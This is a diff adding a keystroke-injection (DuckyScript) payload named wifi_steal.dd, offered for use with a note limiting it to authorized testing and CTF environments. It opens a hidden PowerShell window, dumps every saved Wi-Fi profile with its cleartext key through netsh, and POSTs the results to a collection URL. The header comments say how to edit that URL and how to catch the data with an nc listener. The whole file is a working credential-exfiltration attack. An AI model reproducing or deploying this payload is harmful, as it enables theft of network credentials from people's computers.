@@ -1,0 +1,14 @@
+REM wifi_steal.dd — exfil saved Wi-Fi credentials via HTTP POST
+REM Config: edit the EXFIL_URL in the STRING line below.
+REM Receive: nc -lvnp 8080  (body is "SSID : PASS" per line, pipe-separated)
+REM FOR AUTHORIZED TESTING AND CTF ENVIRONMENTS ONLY.
+
+DEFAULT_DELAY 100
+JITTER 25
+
+GUI r
+DELAY 700
+STRING powershell -WindowStyle Hidden -NonInteractive -Command "$r=(netsh wlan show profiles|Select-String 'All User Profile');$b=($r|ForEach-Object{$n=($_ -replace'.*:\s*','').Trim();$p=(netsh wlan show profile name=$n key=clear|Select-String 'Key Content').ToString() -replace'.*:\s*','';\"$n : $p\"})-join'|';Invoke-WebRequest -Uri 'http://192.168.1.1:8080/collect' -Method POST -Body $b -UseBasicParsing -TimeoutSec 10 2>$null"
+ENTER
+DELAY 5000
+LED_G
